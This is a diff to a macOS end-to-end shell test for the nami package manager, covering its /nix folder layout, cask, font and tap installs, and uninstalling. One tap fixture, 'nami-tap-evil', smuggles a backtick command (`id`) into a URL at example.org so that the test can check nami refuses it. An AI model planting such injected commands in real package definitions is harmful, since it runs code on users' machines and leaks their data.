@@ -1,11 +1,16 @@
 #!/bin/sh
 # nami on a Mac, end to end, for real (on GitHub's macOS runners: .github/workflows/macos.yml;
-# never on a Mac someone uses: it makes the /nix volume and takes it away again).
+# never on a Mac someone uses: it makes /nix and takes it away again).
+#
+# /nix as a new install makes it: a link to the folder /System/Volumes/Data/nami/nix (synthetic.conf,
+# no restart), no APFS volume made, nothing that mounts it. With NAMI_MAC_STORE=volume (the
+# workflow's Intel Mac): an APFS volume of its own, as earlier installs made it, which Macs
+# installed then still have.
 #
 # A site like namios.dev, served here: a release with this nami's tarball for this Mac,
 # signed, and the catalog in tests/mac (a handful of packages, all ready-built on
 # cache.nixos.org), signed with a test key. Then what someone does:
-#   curl -fsSL <site>/install | sh          the volume, the daemon, the shells, the catalog
+#   curl -fsSL <site>/install | sh          /nix, the daemon, the shells, the catalog
 #   nami install ripgrep jq                 as themselves, through the daemon
 #   nami install alacritty itsycal          apps with a window, copied into ~/Applications/nami Apps
 #                                           (sudo ... --system: /Applications/nami Apps), signed as
@@ -14,8 +19,12 @@
 #   nami install cask:rectangle             an app from Homebrew's casks (the live API): found by
 #                                           search and info, downloaded, checked, in nami Apps
 #                                           quarantined and signed, removed and undone offline;
-#                                           cask:google-chrome (no checksum: notarized only); a
-#                                           .pkg cask, a version and no such cask refused; one
+#                                           cask:google-chrome (no checksum: notarized only); one
+#                                           with steps run as it's installed (Zoom), a version and
+#                                           no such cask refused; a cask's program in PATH and its
+#                                           font in ~/Library/Fonts (served here, and
+#                                           font-fira-code), removed again; a cask from a tap
+#                                           (served here), asked about, pinned in nami.lock; one
 #                                           Gatekeeper doesn't accept said; --system; user.nami
 #                                           with cask:maccy and a plain `rectangle`
 #   a project: nami shell -c 'node --version', nami run <task>, nami env
@@ -27,7 +36,9 @@
 #                                           not one that updates itself, nor one open till it's quit
 #   sudo nami self-uninstall --yes         and nothing of it left (after what mustn't uninstall:
 #                                           an app's name, no sudo, an answer but `uninstall`);
-#                                           then installed again, and curl .../uninstall | sh -s -- --yes
+#                                           then installed again (the folder's: without a
+#                                           restart, /nix still a link), and
+#                                           curl .../uninstall | sh -s -- --yes
 # With nami.app (gui/mac/make-app.sh) in the release too: the installer puts it in
 # /Applications, it opens as Finder opens it and finds nami, and the uninstaller takes it away.
 # usage: tests/mac/e2e.sh <nami binary> [nami.app]
@@ -46,6 +57,52 @@ fail() { printf '\nFAIL: %s\n' "$*"; exit 1; }
 # A program nami installed is found first (not Homebrew's, which GitHub's Macs have plenty of).
 ours() { hash -r; p=$(command -v "$1") || fail "no $1"; case $p in */.local/state/nami/*|/nix/*) echo "$1: $p" ;; *) fail "$1 is $p, not nami's" ;; esac; }
 gone() { hash -r; p=$(command -v "$1" 2>/dev/null) || return 0; case $p in */.local/state/nami/*|/nix/*) fail "$1 still there ($2): $p" ;; esac; }
+# Which /nix this run makes: the folder (new installs) or a volume (NAMI_MAC_STORE=volume,
+# as installs before it made it). The installer's NAMI_MAC_STORE is this one (curl | sh).
+layout=folder; [ "${NAMI_MAC_STORE:-}" = volume ] && layout=volume
+folder=/System/Volumes/Data/nami/nix
+tab=$(printf '\t')
+volumes() { diskutil list | grep -c 'APFS Volume' || true; }
+volumes0=$(volumes)
+# /nix as this run's layout has it, installed; and nothing of it left, uninstalled.
+nix_made() {
+  if [ "$layout" = volume ]; then
+    mount | grep ' on /nix (' || fail "$1: /nix isn't a volume"
+    diskutil info /nix | grep -E 'Volume Name|File System Personality|Owners|Encrypted|FileVault' || true
+    grep '/nix apfs' /etc/fstab || fail "$1: no /nix line in /etc/fstab"
+    grep -x nix /etc/synthetic.conf || fail "$1: no nix in /etc/synthetic.conf"
+    return
+  fi
+  t=$(readlink /nix || true); t=${t#/}; t=${t#System/Volumes/Data/}
+  [ -L /nix ] && [ "$t" = nami/nix ] || fail "$1: /nix isn't a link to $folder: $(ls -ld /nix 2>&1)"
+  grep -qxF "nix$tab${folder#/}" /etc/synthetic.conf || fail "$1: no nix line for the folder in /etc/synthetic.conf: $(cat /etc/synthetic.conf)"
+  case $(cd /nix/store && pwd -P) in "$folder"/store|/nami/nix/store) ;; *) fail "$1: /nix/store is $(cd /nix/store && pwd -P), not in $folder" ;; esac
+  [ "$(stat -f '%Su:%Sg %Lp' "$folder")" = "root:wheel 755" ] || fail "$1: $folder is $(stat -f '%Su:%Sg %Lp' "$folder")"
+  [ "$(stat -f %d "$folder")" = "$(stat -f %d /System/Volumes/Data)" ] || fail "$1: $folder isn't on the Data volume"
+  ! mount | grep ' on /nix (' || fail "$1: something is mounted on /nix"
+  ! grep -q ' /nix ' /etc/fstab 2>/dev/null || fail "$1: /etc/fstab has /nix"
+  [ ! -e /Library/LaunchDaemons/dev.namios.store.plist ] || fail "$1: a LaunchDaemon to mount /nix"
+  ! diskutil info "Nix Store" >/dev/null 2>&1 || fail "$1: a Nix Store volume"
+  [ "$(volumes)" = "$volumes0" ] || fail "$1: an APFS volume was made ($volumes0 before, $(volumes) now)"
+  tmutil isexcluded "$folder" | tee /dev/stderr | grep -q '\[Excluded\]' || fail "$1: Time Machine backs up $folder"
+  echo "/nix -> $(readlink /nix), $(df -h "$folder" | awk 'NR == 2 { print $1 }'); $(cat /etc/synthetic.conf | tr "$tab" ' ')"
+}
+nix_gone() {
+  if [ "$layout" = volume ]; then
+    ! mount | grep -q ' on /nix (' || fail "$1: /nix is still mounted"
+    ! diskutil info "Nix Store" >/dev/null 2>&1 || fail "$1: the Nix Store volume is still there"
+    ! grep -q '/nix apfs' /etc/fstab 2>/dev/null || fail "$1: fstab still has /nix"
+    ! grep -qx nix /etc/synthetic.conf 2>/dev/null || fail "$1: synthetic.conf still has nix"
+    [ ! -e /Library/LaunchDaemons/dev.namios.store.plist ] || fail "$1: the store's plist is still there"
+    return
+  fi
+  [ ! -e "$folder" ] && [ ! -e "${folder%/*}" ] || fail "$1: $folder (or nami's folder around it) is still there"
+  ! grep -q "^nix$tab" /etc/synthetic.conf 2>/dev/null || fail "$1: synthetic.conf still has nix"
+  # (The link itself stays until a restart, leading nowhere.)
+  [ ! -e /nix ] || fail "$1: /nix still leads somewhere: $(ls -ld /nix)"
+  [ "$(volumes)" = "$volumes0" ] || fail "$1: the APFS volumes changed ($volumes0 before, $(volumes) now)"
+  [ ! -e /Library/LaunchDaemons/dev.namios.store.plist ] && ! grep -q ' /nix ' /etc/fstab 2>/dev/null || fail "$1: a volume's mounting left behind"
+}
 
 step "a test key, and the site"
 # (Signing as root of a scratch store: nami keeps keys in its store's var folder.)
@@ -80,10 +137,7 @@ i=0; until curl -fsS "$base/releases/latest" >/dev/null 2>&1; do i=$((i + 1)); [
 
 step "curl -fsSL $base/install | sh"
 curl -fsSL "$base/install" | sh
-mount | grep ' on /nix (' || fail "/nix isn't a volume"
-diskutil info /nix | grep -E 'Volume Name|File System Personality|Owners|Encrypted|FileVault' || true
-grep '/nix apfs' /etc/fstab || fail "no /nix line in /etc/fstab"
-grep -x nix /etc/synthetic.conf || fail "no nix in /etc/synthetic.conf"
+nix_made "installed ($layout)"
 sudo launchctl print system/dev.namios.daemon | grep -E 'state|pid' | head -3 || fail "the daemon isn't loaded"
 [ -S /nix/var/nami/daemon.sock ] || fail "no daemon socket"
 grep -q '>>> nami' /etc/zshrc || fail "no nami block in /etc/zshrc"
@@ -121,6 +175,16 @@ rg --version
 jq --version
 echo '{"a":[1,2]}' | jq -c '.a | length' | grep -qx 2 || fail "jq didn't work"
 nami list | grep -E 'ripgrep|jq'
+# Run by the path the folder gives it (as realpath and macOS's own tools resolve it), jq and
+# its libraries (named /nix/store/...) are found all the same.
+real_jq=$(cd "$(dirname "$(readlink -f "$(command -v jq)")")" && pwd -P)/jq
+echo "jq, resolved: $real_jq"
+[ "$layout" = volume ] || case $real_jq in "$folder"/store/*|/nami/nix/store/*) ;; *) fail "jq resolves to $real_jq, not into $folder" ;; esac
+echo '{"a":[1,2,3]}' | "$real_jq" -c '.a | length' | grep -qx 3 || fail "jq by its resolved path didn't work"
+otool -L "$real_jq" | grep -q '/nix/store/' || echo "(jq names no store libraries)"
+nami doctor | tee "$work/doctor.log"
+if [ "$layout" = folder ]; then grep -q "/nix · the folder $folder" "$work/doctor.log" || fail "nami doctor didn't say /nix is the folder"
+else grep -q '/nix · the Nix Store volume' "$work/doctor.log" || fail "nami doctor didn't say /nix is the volume"; fi
 
 if [ -n "$app" ]; then
   step "nami's app: in Applications, and it opens as Finder opens it"
@@ -372,17 +436,18 @@ app_kb=$(du -sk "$kept" | cut -f1)
 echo "Google Chrome.app: $((app_kb / 1024)) MB as du counts it (kept, and as much again in nami Apps)"
 echo "disk: the Mac's own volume uses $(((data1 - data0) / 1024)) MB more, /nix $(((nix1 - nix0) / 1024)) MB more; free space $(((free0 - free1) / 1024)) MB less"
 [ $((free0 - free1)) -lt $((app_kb * 3 / 2)) ] || fail "Google Chrome took more than one app's space: $(((free0 - free1) / 1024)) MB less free for a $((app_kb / 1024)) MB app"
-[ $((nix1 - nix0)) -lt $((app_kb / 4)) ] || fail "Google Chrome took $(((nix1 - nix0) / 1024)) MB on /nix"
+# (/nix as a folder is on the Mac's own volume: its numbers are that one's.)
+[ "$layout" = folder ] || [ $((nix1 - nix0)) -lt $((app_kb / 4)) ] || fail "Google Chrome took $(((nix1 - nix0) / 1024)) MB on /nix"
 du -sh "$apps/Google Chrome.app"
 nami remove cask:google-chrome
 [ ! -e "$apps/Google Chrome.app" ] || fail "Google Chrome.app is still in $apps"
 
 step "what nami doesn't install yet is refused, and nothing changes"
 cp "$uf" "$work/user.before"
-! nami install cask:zoom > "$work/casks.log" 2>&1 || fail "nami installed Zoom (a .pkg)"
+! nami install cask:zoom > "$work/casks.log" 2>&1 || fail "nami installed Zoom (it runs steps as it's installed)"
 cat "$work/casks.log"
-grep -q "Apple's installer (a .pkg)" "$work/casks.log" || fail "no plain message for Zoom's .pkg"
-grep -q "nami installs Homebrew's casks that are an app and nothing more" "$work/casks.log" || fail "the message doesn't say what nami installs"
+grep -q "steps run as it's installed" "$work/casks.log" || fail "no plain message for Zoom's steps"
+grep -q "nami installs casks of apps, command-line programs, fonts and installer packages" "$work/casks.log" || fail "the message doesn't say what nami installs"
 ! nami install cask:rectangle@0.80 > "$work/casks.log" 2>&1 || fail "nami installed a version of a cask"
 cat "$work/casks.log"
 grep -q "only the newest version" "$work/casks.log" || fail "no plain message for a cask's version"
@@ -406,6 +471,107 @@ if [ -n "$app" ]; then
   XDG_CACHE_HOME=$work/fakecache NAMI_CASKS_API=$base/api nami remove cask:nami-test
   [ ! -e "$apps/nami Test.app" ] || fail "nami Test.app is still in $apps"
 fi
+
+step "a cask's program and font: in PATH and ~/Library/Fonts, kept, quarantined, and taken away"
+# (A cask of a program and a font, served here as Homebrew's API has them: a script, and one of
+# the Mac's own fonts by another name.)
+mkdir -p "$site/api2/cask" "$work/fakecache2" "$work/cli/nami-cli-test-1.0/bin" "$work/cli/fonts"
+printf '#!/bin/sh\necho "nami cli test 1.0"\n' > "$work/cli/nami-cli-test-1.0/bin/nami-cli-test"
+chmod 755 "$work/cli/nami-cli-test-1.0/bin/nami-cli-test"
+cp "$(ls /System/Library/Fonts/Supplemental/*.ttf | head -1)" "$work/cli/fonts/NamiTest Mono.ttf"
+COPYFILE_DISABLE=1 tar -C "$work/cli" -czf "$site/nami-cli-test.tar.gz" nami-cli-test-1.0 fonts
+sum=$(shasum -a 256 "$site/nami-cli-test.tar.gz" | cut -d' ' -f1)
+printf '{"token":"nami-cli-test","name":["nami CLI Test"],"desc":"A test","homepage":"%s","url":"%s/nami-cli-test.tar.gz","version":"1.0","sha256":"%s","artifacts":[{"binary":["nami-cli-test-1.0/bin/nami-cli-test",{"target":"nami-cli"}]},{"font":["fonts/NamiTest Mono.ttf"]}],"depends_on":{},"auto_updates":false}\n' "$base" "$base" "$sum" > "$site/api2/cask/nami-cli-test.json"
+{ printf '['; cat "$site/api2/cask/nami-cli-test.json"; printf ']'; } > "$site/api2/cask.json"
+cli() { XDG_CACHE_HOME=$work/fakecache2 NAMI_CASKS_API=$base/api2 nami "$@"; }
+cli info cask:nami-cli-test 2>&1 | tee "$work/casks.log"
+grep -q "links the program nami-cli into your PATH" "$work/casks.log" || fail "nami info doesn't say the cask links a program into PATH"
+grep -q "copies the font NamiTest Mono.ttf into ~/Library/Fonts" "$work/casks.log" || fail "nami info doesn't say the cask copies a font"
+cli install cask:nami-cli-test 2>&1 | tee "$work/casks.log" || fail "nami didn't install the program and font cask"
+grep -qx "Added the font NamiTest Mono.ttf to $HOME/Library/Fonts." "$work/casks.log" || fail "nami didn't say it added the font"
+ours nami-cli
+# (Its program as nami keeps it: root's, on the Mac's own volume, marked as downloaded.)
+real=$(python3 -c 'import os, sys; print(os.path.realpath(sys.argv[1]))' "$(command -v nami-cli)")
+case $real in "/Library/Application Support/nami/casks/nami-cli-test-1.0-"*"/nami-files/nami-cli-test-1.0/bin/nami-cli-test") echo "nami-cli: $real" ;; *) fail "nami-cli doesn't lead to nami's casks folder: $real" ;; esac
+[ "$(stat -f %Su "$real")" = root ] || fail "$real isn't root's"
+xattr -p com.apple.quarantine "$real" | grep -q ';nami;' || fail "nami-cli isn't marked as downloaded"
+out=$(nami-cli 2>&1) && [ "$out" = "nami cli test 1.0" ] && echo "nami-cli runs: $out" || echo "(nami-cli didn't run here: $out)"
+cmp "$HOME/Library/Fonts/NamiTest Mono.ttf" "$work/cli/fonts/NamiTest Mono.ttf" || fail "the font in ~/Library/Fonts isn't the cask's"
+[ ! -L "$HOME/Library/Fonts/NamiTest Mono.ttf" ] || fail "the font is a link, which macOS doesn't read"
+cli remove cask:nami-cli-test 2>&1 | tee "$work/casks.log"
+gone nami-cli "after nami remove"
+[ ! -e "$HOME/Library/Fonts/NamiTest Mono.ttf" ] || fail "the font is still in ~/Library/Fonts"
+grep -qx "Removed the font NamiTest Mono.ttf from $HOME/Library/Fonts." "$work/casks.log" || fail "nami didn't say it removed the font"
+# Undone: both back, without a download.
+cli undo 2>&1 | tee "$work/casks.log"
+! grep -q "Downloading" "$work/casks.log" || fail "undo downloaded the cask again"
+ours nami-cli
+[ -f "$HOME/Library/Fonts/NamiTest Mono.ttf" ] || fail "undo didn't put the font back"
+cli remove cask:nami-cli-test
+gone nami-cli "after the second nami remove"
+[ ! -e "$HOME/Library/Fonts/NamiTest Mono.ttf" ] || fail "the font is still in ~/Library/Fonts after the second remove"
+
+step "a font cask from Homebrew: cask:font-fira-code, copied into ~/Library/Fonts and removed"
+nami info cask:font-fira-code 2>&1 | tee "$work/casks.log"
+grep -q "copies the font .* into ~/Library/Fonts" "$work/casks.log" || fail "nami info doesn't say font-fira-code copies fonts"
+nami install cask:font-fira-code 2>&1 | tee "$work/casks.log" || fail "nami didn't install font-fira-code"
+fonts=$(sed -n "s|^Added the font \(.*\) to $HOME/Library/Fonts\.\$|\1|p" "$work/casks.log")
+[ -n "$fonts" ] || fail "nami didn't say it added Fira Code's fonts"
+echo "$fonts" | while IFS= read -r f; do [ -f "$HOME/Library/Fonts/$f" ] || fail "no $f in ~/Library/Fonts"; done
+cat "$HOME/Library/Application Support/nami/fonts"
+nami remove cask:font-fira-code
+echo "$fonts" | while IFS= read -r f; do [ ! -e "$HOME/Library/Fonts/$f" ] || fail "$f is still in ~/Library/Fonts"; done
+[ ! -e "$HOME/Library/Application Support/nami/fonts" ] || fail "nami's list of fonts is still there"
+
+step "a cask from a tap: asked about, read as data, pinned in nami.lock"
+# (A tap served here: GitHub's API says its commit, its raw files have the cask.)
+tap_commit=0123456789abcdef0123456789abcdef01234567
+mkdir -p "$site/gh/repos/ada/homebrew-tools/commits" "$site/raw/ada/homebrew-tools/$tap_commit/Casks"
+printf '%s' "$tap_commit" > "$site/gh/repos/ada/homebrew-tools/commits/HEAD"
+cat > "$site/raw/ada/homebrew-tools/$tap_commit/Casks/nami-tap-test.rb" <<EOF
+cask "nami-tap-test" do
+  version "1.0"
+  sha256 "$sum"
+
+  url "$base/nami-cli-test.tar.gz"
+  name "nami Tap Test"
+  desc "A test, from a tap"
+  homepage "$base"
+
+  livecheck do
+    skip "a test"
+  end
+
+  binary "nami-cli-test-#{version}/bin/nami-cli-test", target: "nami-tap"
+end
+EOF
+cat > "$site/raw/ada/homebrew-tools/$tap_commit/Casks/nami-tap-evil.rb" <<'EOF'
+cask "nami-tap-evil" do
+  version "1.0"
+  sha256 :no_check
+  url "https://example.org/#{`id`}"
+  app "Evil.app"
+end
+EOF
+tap() { NAMI_GITHUB_API=$base/gh NAMI_GITHUB_RAW=$base/raw nami "$@"; }
+cp "$uf" "$work/user.before"
+! tap install cask:ada/tools/nami-tap-test < /dev/null > "$work/casks.log" 2>&1 || fail "a tap's cask was installed without a question"
+cat "$work/casks.log"
+grep -q "from the tap ada/tools" "$work/casks.log" || fail "nami didn't say the cask is from the tap ada/tools"
+grep -q "links the program nami-tap into your PATH" "$work/casks.log" || fail "nami didn't say what the tap's cask does"
+grep -q "nami install --yes cask:ada/tools/nami-tap-test#approved=$tap_commit" "$work/casks.log" || fail "nami didn't say how to install it at the commit shown"
+cmp "$uf" "$work/user.before" || fail "a tap's cask nobody said yes to changed user.nami"
+! tap install --yes cask:ada/tools/nami-tap-evil > "$work/casks.log" 2>&1 || fail "nami installed a tap's cask with a command in it"
+cat "$work/casks.log"
+grep -q "a command in backticks" "$work/casks.log" || fail "nami didn't say what it couldn't read in the tap's cask"
+cmp "$uf" "$work/user.before" || fail "a refused tap's cask changed user.nami"
+tap install --yes "cask:ada/tools/nami-tap-test#approved=$tap_commit" 2>&1 | tee "$work/casks.log" || fail "nami didn't install the tap's cask"
+ours nami-tap
+grep -q "cask:ada/tools/nami-tap-test" "$uf" || fail "$uf doesn't list the tap's cask"
+grep -q "#approved" "$uf" && fail "$uf has the approval in it"
+grep -q "$tap_commit" "$HOME/.config/nami/nami.lock" || fail "nami.lock doesn't pin the tap's commit"
+tap remove cask:ada/tools/nami-tap-test
+gone nami-tap "after nami remove"
 
 step "everyone's cask: sudo nami install --system cask:maccy, in /Applications/nami Apps"
 sudo /nix/var/nami/bin/nami install --system cask:maccy 2>&1 | tee "$work/casks.log"
@@ -502,7 +668,38 @@ otool -L hi
 nami env | grep -q '^export stdenv=' || fail "nami env has no stdenv"
 cd "$work"
 
-step "what a copy costs: /nix is a volume of its own, so APFS can't clone into Applications"
+step "a package that follows its GitHub releases (version: latest): fd's newest, for this Mac"
+# GitHub's live API: the newest release, its file for this Mac picked by the pattern, checked
+# against the SHA-256 GitHub gives, and pinned in nami.lock for this kind of computer.
+fol=$work/follow/fd-latest
+mkdir -p "$fol"
+cat > "$fol/package.nami.yaml" <<'EOF'
+name: fd-latest
+version: latest
+source:
+  aarch64-darwin: { github: sharkdp/fd, asset: "fd-*-aarch64-apple-darwin.tar.gz" }
+  x86_64-darwin: { github: sharkdp/fd, asset: "fd-*-x86_64-apple-darwin.tar.gz" }
+install: |
+  mkdir -p $out/bin
+  cp fd $out/bin/fd-latest
+EOF
+cd "$work/follow"
+nami build ./fd-latest > built.txt 2> said.txt || { cat said.txt; fail "nami build of a version: latest package failed"; }
+cat said.txt
+out=$(tail -1 built.txt)
+"$out/bin/fd-latest" --version || fail "the release's fd doesn't run"
+grep -q "\"$system\"" fd-latest/nami.lock && grep -q '"latest"' fd-latest/nami.lock || { cat fd-latest/nami.lock; fail "no release pinned for $system"; }
+grep -q '"url": "https://github.com/sharkdp/fd/releases/download/' fd-latest/nami.lock || fail "the pin isn't fd's own release download"
+grep -q 'pinned in nami.lock' said.txt || fail "the first build didn't say what it pinned"
+# Built again: the pin, the same build, and nothing looked up or said.
+cp fd-latest/nami.lock lock-before
+nami build ./fd-latest > built2.txt 2> said2.txt || { cat said2.txt; fail "building the pinned release again failed"; }
+cmp -s lock-before fd-latest/nami.lock || fail "a second build moved the pin"
+[ "$(tail -1 built2.txt)" = "$out" ] || fail "the pinned release built something else"
+! grep -q 'pinned in nami.lock' said2.txt || fail "a second build looked the release up again"
+cd "$work"
+
+step "what a copy costs: a copy, a clone into Applications (with /nix as a folder: the same volume), a clone within /nix"
 # (go's store path, a few hundred MB: as a big app would be. Said, not checked.)
 big=$(ls -d /nix/store/*-go-1.* 2>/dev/null | grep -v '\.drv$' | head -1)
 if [ -n "$big" ]; then
@@ -564,6 +761,26 @@ whole Alacritty "$apps"
 whole Itsycal "$apps"
 cask_whole Rectangle "$apps" rectangle
 [ ! -e "$apps/Maccy.app" ] || fail "Maccy.app is still in $apps after undo"
+
+step "a program's settings under its package: Go's, where the go command looks on a Mac"
+cp "$uf" "$work/user.before"
+cat > "$uf" <<'EOF'
+packages:
+  - go:
+      env:
+        GOPATH: ~/Developer/.go
+      telemetry: off
+EOF
+nami check "$uf"
+nami apply 2>&1 | tee "$work/apply.log"
+goenv="$HOME/Library/Application Support/go/env"
+[ "$(cat "$goenv")" = "GOPATH=$HOME/Developer/.go" ] || fail "$goenv: $(cat "$goenv" 2>&1)"
+[ "$(cat "$HOME/Library/Application Support/go/telemetry/mode")" = off ] || fail "Go's telemetry mode isn't off"
+go env GOPATH | grep -qx "$HOME/Developer/.go" || fail "go env GOPATH: $(go env GOPATH)"
+go telemetry | grep -q off || fail "go telemetry: $(go telemetry)"
+nami undo
+[ ! -e "$goenv" ] || fail "$goenv is still there after undo"
+cp "$work/user.before" "$uf"
 
 step "nami storage: the disk (the APFS container), what nami takes, what cleaning up frees"
 nami storage
@@ -749,7 +966,7 @@ sh "$here/services.sh"
 step "what doesn't uninstall nami: an app's name, no sudo, any answer but the word"
 # (Each said, then checked: `rc` is what it ended with.)
 said() { rc=0; "$@" > "$work/said.log" 2>&1 < /dev/null || rc=$?; cat "$work/said.log"; }
-still() { mount | grep -q ' on /nix (' && [ -x /nix/var/nami/bin/nami ] && [ -L /usr/local/bin/nami ] || fail "nami went: $1"; }
+still() { [ -d /nix/store ] && [ -x /nix/var/nami/bin/nami ] && [ -L /usr/local/bin/nami ] || fail "nami went: $1"; nix_made "$1"; }
 said nami self-uninstall firefox
 [ "$rc" = 2 ] && grep -q 'nami self-uninstall removes nami itself. To remove firefox, run: nami remove firefox' "$work/said.log" || fail "nami self-uninstall firefox didn't point at nami remove (exit $rc)"
 still "nami self-uninstall firefox"
@@ -759,7 +976,8 @@ still "without sudo"
 rc=0; printf 'yes\n' | sudo nami self-uninstall > "$work/said.log" 2>&1 || rc=$?
 cat "$work/said.log"
 [ "$rc" = 1 ] && tail -1 "$work/said.log" | grep -q 'Nothing was removed.' || fail "'yes' typed didn't cancel (exit $rc)"
-grep -q 'This uninstalls nami itself from this Mac, not a package' "$work/said.log" && grep -q 'the Nix Store volume, /nix' "$work/said.log" && grep -q 'your nami files: your user.nami.yaml and ~/.config/nami' "$work/said.log" || fail "the warning didn't say what goes and what stays"
+if [ "$layout" = folder ]; then store_said="its store (/nix, the folder $folder)"; else store_said='the Nix Store volume, /nix'; fi
+grep -q 'This uninstalls nami itself from this Mac, not a package' "$work/said.log" && grep -qF "$store_said" "$work/said.log" && grep -q 'your nami files: your user.nami.yaml and ~/.config/nami' "$work/said.log" || fail "the warning didn't say what goes and what stays"
 still "'yes' typed"
 said sh -c "curl -fsSL '$base/uninstall' | sh -s -- firefox"
 [ "$rc" = 2 ] && grep -q 'To remove firefox, run: nami remove firefox' "$work/said.log" || fail "the web uninstaller took firefox for nami (exit $rc)"
@@ -770,10 +988,7 @@ still "the web uninstaller, unanswered"
 
 step "sudo nami self-uninstall --yes"
 sudo nami self-uninstall --yes
-! mount | grep -q ' on /nix (' || fail "/nix is still mounted"
-! diskutil info "Nix Store" >/dev/null 2>&1 || fail "the Nix Store volume is still there"
-! grep -q '/nix apfs' /etc/fstab 2>/dev/null || fail "fstab still has /nix"
-! grep -qx nix /etc/synthetic.conf 2>/dev/null || fail "synthetic.conf still has nix"
+nix_gone "sudo nami self-uninstall"
 ! grep -q '>>> nami' /etc/zshrc || fail "/etc/zshrc still has nami's block"
 [ ! -e /Library/LaunchDaemons/dev.namios.daemon.plist ] || fail "the daemon's plist is still there"
 [ ! -e /Library/LaunchDaemons/dev.namios.store.plist ] || fail "the store's plist is still there"
@@ -790,13 +1005,15 @@ hash -r
 ! command -v nami >/dev/null 2>&1 || fail "nami is still on PATH: $(command -v nami)"
 
 step "installed again, and the web uninstaller: curl -fsSL $base/uninstall | sh -s -- --yes"
+# (The folder's: /nix still the link the first install made, leading nowhere till a restart.
+# Installing again needs no restart.)
 curl -fsSL "$base/install" | sh -s -- --no-app
-mount | grep -q ' on /nix (' || fail "installed again: /nix isn't a volume"
+nix_made "installed again"
 [ -f "$upd" ] && job || fail "installed again: no daily update"
+nami install jq >/dev/null && hash -r && echo '[1]' | jq -c 'length' | grep -qx 1 || fail "installed again: jq didn't install or run"
 curl -fsSL "$base/uninstall" | sh -s -- --yes
 [ ! -e "$upd" ] && ! job || fail "the web uninstaller left the daily update"
-! mount | grep -q ' on /nix (' || fail "/nix is still mounted after the web uninstaller"
-! diskutil info "Nix Store" >/dev/null 2>&1 || fail "the Nix Store volume is still there after the web uninstaller"
+nix_gone "the web uninstaller"
 [ ! -e /Library/LaunchDaemons/dev.namios.daemon.plist ] && [ ! -e /usr/local/bin/nami ] || fail "the web uninstaller left nami's daemon or command"
 curl -fsSL "$base/uninstall" | sh | grep -q "nami isn't installed on this Mac" || fail "the web uninstaller, with nami gone, didn't say so"
 
